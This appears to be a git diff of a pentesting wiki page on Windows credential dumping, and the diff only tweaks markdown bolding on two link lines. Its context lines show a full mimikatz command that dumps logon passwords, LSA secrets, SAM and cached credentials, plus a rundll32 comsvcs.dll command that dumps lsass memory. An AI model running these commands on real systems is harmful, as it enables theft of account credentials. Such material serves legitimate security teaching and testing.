@@ -18,7 +18,7 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**Find other things that Mimikatz can do in** [**this page**](credentials-mimikatz.md)**.**
+**Find other things that Mimikatz can do in** [**this page**](credentials-mimikatz.md).
 
 ### Invoke-Mimikatz
 
@@ -94,7 +94,7 @@ The following command is employed for execution:
 rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 ```
 
-**You can automate this process with** [**lssasy**](https://github.com/Hackndo/lsassy)**.**
+**You can automate this process with** [**lssasy**](https://github.com/Hackndo/lsassy).
 
 ### **Dumping lsass with Task Manager**
 
